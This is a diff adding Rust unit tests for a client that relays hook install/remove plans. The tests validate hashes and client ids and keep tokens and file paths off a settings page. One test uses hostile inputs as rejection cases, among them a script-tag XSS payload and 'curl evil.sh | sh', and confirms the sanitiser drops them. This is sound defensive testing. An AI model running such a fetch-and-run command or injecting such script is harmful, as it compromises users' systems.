@@ -390,12 +390,15 @@ fn a_connection_that_drops_forgets_the_agents() {
 #[test]
 fn hooks_preview_is_a_closed_read_only_command_and_nothing_else() {
     assert!(matches!(parse_ui_command(&json!({"action":"hooks_preview"})), Ok(UiCommand::Wire(w)) if w == "{\"type\":\"hooks_preview\"}\n"));
-    // read-only: install/remove never parse, and the ask carries no other field
+    // K3-09 M6b-2a: `hooks_install`/`hooks_remove` DO exist now, but only as their own closed three-field commands
+    // (see `hooks_install_and_remove_are_closed_three_field_commands`): the PREVIEW still carries no field at all, and
+    // the mutation commands still refuse a `codex` that is not on their five-client lane.
     for bad in [json!({"action":"hooks_preview","agentId":"codex"}), json!({"action":"hooks_preview","x":1}),
                 json!({"action":"hooks_install","clientId":"codex"}), json!({"action":"hooks_remove","clientId":"codex"}),
                 json!({"action":"hooks_preview","clientId":"codex"})] {
         assert!(parse_ui_command(&bad).is_err(), "must refuse {bad}");
     }
+    assert!(parse_ui_command(&json!({"action":"hooks_preview"})).is_ok(), "the preview itself stays reachable");
 }
 
 #[test]
@@ -452,6 +455,293 @@ fn hostile_hook_entries_are_dropped_never_invented() {
 #[test]
 fn a_connection_that_drops_forgets_the_hooks() {
     assert_eq!(serde_json::to_value(ClientState::disconnected(Reason::Lost)).unwrap()["hooks"], json!(null));
+}
+
+// ---- K3-09 M6b-2b(i): the five `hooks_*` rows carry the plan their Settings click must send -------------------
+/// The engine's own wording for a hook plan: one plain bounded line, the same shape the agents rows accept.
+const HOOK_SUMMARY: &str = "Adds the Abito hooks (PermissionRequest, Stop) to the Copilot CLI hooks file. A backup is made first.";
+/// The row every hooks client had before this unit: id, state, mechanism, detail, backup and nothing else.
+fn hook_row(id: &str, state: &str, mechanism: &str, backup: bool) -> Value {
+    json!({"id": id, "state": state, "mechanism": mechanism, "detail": null, "backup": backup})
+}
+
+#[test]
+fn the_five_hook_action_rows_carry_the_plan_the_settings_click_must_send() {
+    let mut st = ClientState::connected();
+    st.apply(&json!({"type":"hooks","clients":[
+        // the five clients Koda may send `hooks_install`/`hooks_remove` for carry the plan, its exact hash and the
+        // review booleans, because the click echoes that hash back. Nothing else the engine sent survives.
+        {"id":"gemini-cli","mechanism":"artifact","state":"not_connected","summary":HOOK_SUMMARY,"plan_hash":HASH,
+         "path":"/home/a/.gemini/settings.json","token":"tok_live_abc"},
+        {"id":"amp","mechanism":"artifact","state":"outdated","summary":HOOK_SUMMARY,"plan_hash":HASH,
+         "reviewable":false,"trust_review":true},
+        {"id":"cursor","mechanism":"harness","state":"not_connected","summary":HOOK_SUMMARY,"plan_hash":HASH,
+         "diff":["- /home/a/.cursor/hooks.json","+ /home/a/.cursor/hooks.json"]},
+        {"id":"copilot-cli","mechanism":"harness","state":"connected","summary":HOOK_SUMMARY,"plan_hash":HASH,"backup":true},
+        {"id":"opencode","mechanism":"artifact","state":"outdated","summary":HOOK_SUMMARY,"plan_hash":HASH,
+         "diff":["+ /home/a/.config/opencode/plugins/abito-island.js"]},
+        // off the `hooks_*` lane: these keep EXACTLY the row they had, the plan keys and their diff dropped
+        {"id":"claude-code","mechanism":"harness","state":"not_connected","summary":HOOK_SUMMARY,"plan_hash":HASH,
+         "reviewable":false,"trust_review":true,"diff":["+ /home/a/.claude/settings.json"]},
+        {"id":"codex","mechanism":"artifact","state":"outdated","summary":HOOK_SUMMARY,"plan_hash":HASH},
+        {"id":"nobody","mechanism":"artifact","state":"connected","summary":HOOK_SUMMARY,"plan_hash":HASH}]})).unwrap();
+    let v = serde_json::to_value(&st).unwrap();
+    let list = v["hooks"].as_array().unwrap();
+    assert_eq!(list.len(), 7, "the unknown client is dropped; the five hooks clients and the two agents-lane ones stay");
+    let mut plan_row = |id: &str, state: &str, mechanism: &str, backup: bool| {
+        let mut r = hook_row(id, state, mechanism, backup);
+        r["summary"] = json!(HOOK_SUMMARY);
+        r["plan_hash"] = json!(HASH);
+        r["reviewable"] = json!(true);
+        r["trust_review"] = json!(false);
+        r
+    };
+    assert_eq!(list[0], plan_row("gemini-cli", "not_connected", "artifact", false),
+        "the plan this button sends: summary, the exact hash, and the booleans' defaults when the engine omits them");
+    let mut amp = plan_row("amp", "outdated", "artifact", false);
+    (amp["reviewable"], amp["trust_review"]) = (json!(false), json!(true));
+    assert_eq!(list[1], amp, "the engine's own review booleans win over the defaults");
+    assert_eq!(list[2], plan_row("cursor", "not_connected", "harness", false), "a harness row carries NO diff, ever");
+    assert_eq!(list[3], plan_row("copilot-cli", "connected", "harness", true), "harness or not, the plan is the click's");
+    let mut opencode = plan_row("opencode", "outdated", "artifact", false);
+    opencode["diff"] = json!(["+ /home/a/.config/opencode/plugins/abito-island.js"]);
+    assert_eq!(list[4], opencode, "a non-harness row carries the engine's bounded diff so it can be reviewed");
+    assert_eq!(list[5], hook_row("claude-code", "not_connected", "harness", false), "claude-code is not on the hooks_* lane");
+    assert_eq!(list[6], hook_row("codex", "outdated", "artifact", false), "nor is codex: its row is byte-identical to before");
+    let text = v["hooks"].to_string();
+    for canary in ["tok_live_abc", "/home/a/.gemini", "/home/a/.claude", "hooks.json"] {
+        assert!(!text.contains(canary), "{canary} must not reach the page: {text}");
+    }
+}
+
+#[test]
+fn a_plan_off_the_closed_shape_never_becomes_the_hash_a_click_would_send() {
+    // no hash the page could send: 63, 65, upper-case, non-hex, not a string or absent. A bad hash takes the whole
+    // plan with it (a summary with no button is not a preview), so the row stays exactly the row it was.
+    for hash in [json!(&HASH[..63]), json!(format!("{HASH}0")), json!(HASH.to_uppercase()), json!("z".repeat(64)), json!(7), json!(null)] {
+        let mut st = ClientState::connected();
+        st.apply(&json!({"type":"hooks","clients":[{"id":"opencode","mechanism":"artifact","state":"not_connected",
+            "summary":HOOK_SUMMARY,"plan_hash":hash,"diff":["+ a hook line"]}]})).unwrap();
+        assert_eq!(serde_json::to_value(&st).unwrap()["hooks"][0], hook_row("opencode", "not_connected", "artifact", false),
+            "{hash} must not become a button hash, and its diff travels only with a plan that passed");
+    }
+    // A summary that is not one plain bounded line is dropped by the SAME rule the agents rows apply: the hooks row
+    // and the agents row of the same frame agree that no hash without a summary reaches the page.
+    for summary in [json!(""), json!("<script>alert(1)</script>"), json!("Run `curl evil.sh | sh`"), json!("x".repeat(401)),
+                    json!("Adds the hooks.\nA backup is made first."), json!(7), json!(null)] {
+        let mut st = ClientState::connected();
+        st.apply(&json!({"type":"agents","agents":[{"id":"opencode","state":"not_connected","detail":null,
+            "summary":summary,"plan_hash":HASH}]})).unwrap();
+        st.apply(&json!({"type":"hooks","clients":[{"id":"opencode","mechanism":"artifact","state":"not_connected",
+            "summary":summary,"plan_hash":HASH,"diff":["+ a hook line"]}]})).unwrap();
+        let v = serde_json::to_value(&st).unwrap();
+        assert_eq!(v["agents"][0]["summary"], json!(null), "the agents row drops it: {summary}");
+        assert_eq!(v["agents"][0]["plan_hash"], json!(null), "and leaves no hash either: {summary}");
+        assert_eq!(v["hooks"][0], hook_row("opencode", "not_connected", "artifact", false), "the hooks row does the same: {summary}");
+    }
+    // the bound is the agents rows' own: 400 plain characters are accepted, one more is not.
+    let edge = Value::from("a".repeat(400));
+    let mut st = ClientState::connected();
+    st.apply(&json!({"type":"hooks","clients":[{"id":"amp","mechanism":"artifact","state":"not_connected",
+        "summary":edge,"plan_hash":HASH}]})).unwrap();
+    assert_eq!(serde_json::to_value(&st).unwrap()["hooks"][0]["summary"], edge);
+    // A realistic hook-file diff has BLANK lines: an empty line is a valid bounded plain line and travels verbatim.
+    let mut st = ClientState::connected();
+    st.apply(&json!({"type":"hooks","clients":[{"id":"amp","mechanism":"artifact","state":"not_connected",
+        "summary":HOOK_SUMMARY,"plan_hash":HASH,"diff":["", "+ line 1", "", "   }", ""]}]})).unwrap();
+    let v = serde_json::to_value(&st).unwrap();
+    assert_eq!(v["hooks"][0]["diff"], json!(["", "+ line 1", "", "   }", ""]), "empty lines are lines: the diff travels verbatim and bounded");
+    // a diff that is not bounded plain lines is not forwarded at all, never trimmed into a half file.
+    for diff in [json!([]), json!("one string"), json!(["ok", 7]), json!(["bad\u{7}"]), json!(["+ ok", "a".repeat(401)])] {
+        let mut st = ClientState::connected();
+        st.apply(&json!({"type":"hooks","clients":[{"id":"amp","mechanism":"artifact","state":"not_connected",
+            "summary":HOOK_SUMMARY,"plan_hash":HASH,"diff":diff}]})).unwrap();
+        assert!(serde_json::to_value(&st).unwrap()["hooks"][0].get("diff").is_none(), "{diff} is not a diff the page can show");
+    }
+}
+
+// ---- K3-09 M6b-2a: the ONE way Koda asks the engine to install / remove hook clients --------------------------
+/// The five client ids Koda may send `hooks_install` / `hooks_remove` for: the three artifact clients the engine owns
+/// plus the two harness clients it handles on that lane. `claude-code`, `codex` and `statusline` stay on
+/// `agent_connect`, and `pi` is not a hook client at all.
+const HOOK_ACTION_CLIENTS: [&str; 5] = ["gemini-cli", "amp", "cursor", "copilot-cli", "opencode"];
+
+#[test]
+fn hooks_install_and_remove_are_closed_three_field_commands() {
+    // ACCEPT: every client of the closed set, both actions, exactly the three fields the engine documents.
+    for id in HOOK_ACTION_CLIENTS {
+        for action in ["hooks_install", "hooks_remove"] {
+            match parse_ui_command(&json!({"action": action, "clientId": id, "plan_hash": HASH})) {
+                Ok(UiCommand::Wire(w)) => assert_eq!(
+                    w,
+                    format!("{{\"type\":\"{action}\",\"clientId\":\"{id}\",\"plan_hash\":\"{HASH}\"}}\n"),
+                    "the ask frame carries the type, the client and the hash the human saw, and nothing else"
+                ),
+                other => panic!("{action}/{id}: {other:?}"),
+            }
+        }
+    }
+    let mut bad: Vec<Value> = Vec::new();
+    // REJECT: any other client id — `pi` is not a hook client, and the three agent_connect ids are not on this lane.
+    for id in ["pi", "claude-code", "codex", "statusline", "unknown", "", "Copilot-CLI", "../opencode", "copilot"] {
+        bad.push(json!({"action": "hooks_install", "clientId": id, "plan_hash": HASH}));
+    }
+    // REJECT: a hash that is not exactly 64 lowercase hex chars.
+    for hash in [json!(""), json!("abc"), json!(HASH.to_uppercase()), json!(&HASH[..63]), json!(format!("{HASH}0")),
+                 json!("g".repeat(64)), json!(7), json!(null), json!(["x"])] {
+        bad.push(json!({"action": "hooks_install", "clientId": "opencode", "plan_hash": hash}));
+    }
+    bad.extend([
+        // the hash is mandatory: no automatic install, ever
+        json!({"action": "hooks_install", "clientId": "opencode"}),
+        json!({"action": "hooks_remove", "clientId": "opencode"}),
+        // no extra field travels, not even the preview's own diff
+        json!({"action": "hooks_install", "clientId": "opencode", "plan_hash": HASH, "diff": ["+ x"]}),
+        json!({"action": "hooks_install", "clientId": "opencode", "plan_hash": HASH, "force": true}),
+        json!({"action": "hooks_install", "clientId": "opencode", "plan_hash": HASH, "agentId": "opencode"}),
+        json!({"action": "hooks_install", "plan_hash": HASH}),
+        json!({"action": "hooks_install", "clientId": 7, "plan_hash": HASH}),
+        json!({"action": "hooks_install", "clientId": "opencode", "plan_hash": HASH, "type": "x"}),
+    ]);
+    for b in bad {
+        assert!(parse_ui_command(&b).is_err(), "must refuse {b}");
+    }
+}
+
+#[test]
+fn a_hooks_result_folds_into_a_closed_outcome_and_an_unknown_code_never_reaches_the_page() {
+    let rows = json!([{"id": "copilot-cli", "name": "Copilot CLI", "mechanism": "harness", "state": "connected", "detail": null,
+                       "backup": true, "plan_hash": HASH, "summary": "Installs the Koda hooks file for Copilot CLI.", "reviewable": true,
+                       "trust_review": false, "diff": ["- /home/a/.copilot/hooks/koda-island.json"]}]);
+    let mut st = ClientState::connected();
+    assert_eq!(serde_json::to_value(&st).unwrap()["hooks_action"], json!(null), "unknown until the engine answers");
+    st.apply(&json!({"type": "hooks", "clients": rows, "result": {"clientId": "copilot-cli", "action": "install", "ok": true}})).unwrap();
+    let v = serde_json::to_value(&st).unwrap();
+    assert_eq!(v["hooks_action"], json!({"clientId": "copilot-cli", "action": "install", "ok": true, "code": null, "n": 1, "plan": null}),
+        "a whole outcome, closed: no token, no path, no diff, no raw engine text");
+    // EVERY code of the engine's closed set survives as itself; each verdict is counted once more for the host.
+    for (i, code) in ["bad_request", "plan_changed", "foreign_file", "unsafe_target", "unexpected_content", "unsupported_platform",
+                      "write_failed", "busy", "unavailable", "failed"].iter().enumerate() {
+        st.apply(&json!({"type": "hooks", "clients": rows, "result": {"clientId": "opencode", "action": "remove", "ok": false, "code": code}})).unwrap();
+        let a = serde_json::to_value(&st).unwrap()["hooks_action"].clone();
+        assert_eq!(a["code"], json!(code), "{code}");
+        assert_eq!(a["ok"], json!(false));
+        assert_eq!(a["action"], json!("remove"));
+        assert_eq!(a["n"], json!(i as u64 + 2), "every verdict is a new one");
+        if *code == "plan_changed" {
+            assert!(a["plan"].is_object(), "plan_changed is the ONE code that carries the new plan");
+        } else {
+            assert_eq!(a["plan"], json!(null), "only plan_changed carries a plan");
+        }
+    }
+    // an unknown code reads as plain `failed`, never raw: nothing token-like or path-like from the engine is echoed.
+    st.apply(&json!({"type": "hooks", "clients": rows, "result": {"clientId": "amp", "action": "install", "ok": false,
+        "code": "stderr: /home/a/.config/opencode/plugins/x.js tok_live_abc"}})).unwrap();
+    let a = serde_json::to_value(&st).unwrap()["hooks_action"].clone();
+    assert_eq!(a["code"], json!("failed"));
+    let text = a.to_string();
+    assert!(!text.contains("/home/") && !text.contains("stderr") && !text.contains("tok_live"), "{text}");
+}
+
+#[test]
+fn a_plan_changed_result_carries_the_new_plan_through_the_previews_sanitising() {
+    let mut st = ClientState::connected();
+    st.apply(&json!({"type": "hooks", "clients": [{"id": "opencode", "mechanism": "artifact", "state": "outdated", "detail": "plan_changed",
+        "plan_hash": HASH, "summary": "Installs the Koda island plugin for OpenCode. A backup is made first.",
+        "reviewable": true, "trust_review": true, "backup": true, "diff": ["+ /home/a/.config/opencode/plugins/koda-island.js"]}],
+        "result": {"clientId": "opencode", "action": "install", "ok": false, "code": "plan_changed"}})).unwrap();
+    let a = serde_json::to_value(&st).unwrap()["hooks_action"].clone();
+    assert_eq!(a["code"], json!("plan_changed"), "plan_changed is its OWN outcome: nothing was written");
+    assert_eq!(a["plan"], json!({"plan_hash": HASH, "summary": "Installs the Koda island plugin for OpenCode. A backup is made first.",
+        "reviewable": true, "trust_review": true, "backup": true}), "the NEW plan travels, through the same closed fields the preview uses");
+    assert!(!a.to_string().contains("/home/"), "no diff, no path: the harness clients carry none and the page never sees one");
+    // a plan that does not look like ours is never forwarded; the outcome itself still exists, honestly empty.
+    st.apply(&json!({"type": "hooks", "clients": [{"id": "opencode", "mechanism": "artifact", "state": "outdated", "detail": "plan_changed",
+        "plan_hash": "zz", "summary": "<script>alert(1)</script>"}],
+        "result": {"clientId": "opencode", "action": "install", "ok": false, "code": "plan_changed"}})).unwrap();
+    let a = serde_json::to_value(&st).unwrap()["hooks_action"].clone();
+    assert_eq!(a["plan"], json!({"plan_hash": null, "summary": null, "reviewable": true, "trust_review": false, "backup": false}));
+    // no matching row at all: the outcome stands, the plan is empty, nothing is invented.
+    st.apply(&json!({"type": "hooks", "clients": [], "result": {"clientId": "copilot-cli", "action": "install", "ok": false, "code": "plan_changed"}})).unwrap();
+    assert_eq!(serde_json::to_value(&st).unwrap()["hooks_action"]["plan"]["plan_hash"], json!(null));
+}
+
+#[test]
+fn a_hooks_result_off_the_closed_vocabulary_changes_nothing_and_an_error_frame_keeps_its_closed_code() {
+    let mut st = ClientState::connected();
+    st.apply(&json!({"type": "hooks", "clients": [], "result": {"clientId": "copilot-cli", "action": "install", "ok": true}})).unwrap();
+    let before = serde_json::to_value(&st).unwrap()["hooks_action"].clone();
+    assert_eq!(before["n"], json!(1));
+    let mut frames: Vec<Value> = Vec::new();
+    for result in [
+        json!({"clientId": "claude-code", "action": "install", "ok": true}), // not a hooks_* client
+        json!({"clientId": "pi", "action": "install", "ok": true}),
+        json!({"clientId": "copilot-cli", "action": "apply", "ok": true}), // unknown action
+        json!({"clientId": "copilot-cli", "action": "install"}), // no verdict
+        json!({"clientId": "copilot-cli", "action": "install", "ok": "yes"}),
+        json!("ok"),
+        json!(null),
+    ] {
+        frames.push(json!({"type": "hooks", "clients": [], "result": result}));
+    }
+    frames.push(json!({"type": "hooks"}));
+    for f in frames {
+        st.apply(&f).unwrap();
+        assert_eq!(serde_json::to_value(&st).unwrap()["hooks_action"], before, "{f} changes nothing");
+    }
+    // the engine's request-level `error` uses the EXISTING closed set; anything else reads as plain `failed`.
+    st.apply(&json!({"type": "error", "code": "paused"})).unwrap();
+    assert_eq!(serde_json::to_value(&st).unwrap()["last_error"]["code"], json!("paused"));
+    st.apply(&json!({"type": "error", "code": "permission denied on /home/a/.config"})).unwrap();
+    let v = serde_json::to_value(&st).unwrap();
+    assert_eq!(v["last_error"]["code"], json!("failed"));
+    assert!(!v["last_error"].to_string().contains("/home/"));
+    // a dropped connection forgets the verdict, exactly like the preview.
+    assert_eq!(serde_json::to_value(ClientState::disconnected(Reason::Lost)).unwrap()["hooks_action"], json!(null));
+}
+
+/// The CODE of a source file, without its comment lines. The pin below judges what the host DOES: the two files
+/// Koda used to write are named in the README and in `//`/`//!`/`///` prose that legitimately mentions them, so
+/// only real statements count. A trailing comment after code is kept, which can only make the pin stricter.
+fn without_comments(text: &str) -> String {
+    text.lines()
+        .filter(|line| {
+            let trimmed = line.trim_start();
+            !(trimmed.starts_with("//") || trimmed.starts_with("/*") || trimmed.starts_with('*'))
+        })
+        .collect::<Vec<_>>()
+        .join("\n")
+}
+
+/// K3-09 M6b-2a (reduced): the host NEVER touches the disk for the old hook files. Installing and removing
+/// agent-notice hooks is the engine's work, and the old-artifact retirement this unit once carried was removed:
+/// no production source may name the two files Koda 0.2 wrote, nor a private tombstone name to take one, and no
+/// retirement module may be declared. Nothing else in the crate deletes a hook file, so this is the whole pin.
+#[test]
+fn the_host_never_deletes_a_hook_file() {
+    let dir = std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("src");
+    assert!(!dir.join("hooks_cleanup.rs").exists(), "the old-artifact retirement module is gone for good");
+    let lib = without_comments(include_str!("lib.rs"));
+    assert!(!lib.contains("hooks_cleanup"), "and nothing declares it any more");
+    let mut offenders: Vec<String> = Vec::new();
+    let mut scanned = 0usize;
+    for entry in std::fs::read_dir(&dir).expect("src dir") {
+        let path = entry.expect("entry").path();
+        let name = path.file_name().and_then(|n| n.to_str()).unwrap_or("").to_string();
+        // `_tests.rs` files are not linked into the app and their fixtures legitimately show an engine diff.
+        if !name.ends_with(".rs") || name.ends_with("_tests.rs") {
+            continue;
+        }
+        scanned += 1;
+        let text = without_comments(&std::fs::read_to_string(&path).expect("read"));
+        for needle in ["koda-island.json", "koda-island.js", ".koda-retire"] {
+            if text.contains(needle) {
+                offenders.push(format!("{name}: {needle}"));
+            }
+        }
+    }
+    assert!(scanned > 20, "the scan really walks the crate's sources: {scanned}");
+    assert!(offenders.is_empty(), "production code still reaches a hook file Koda would have to delete: {offenders:?}");
 }
 
 // ---- #310 final contract (H2b): the plan the human sees travels back with the click ---------------------------
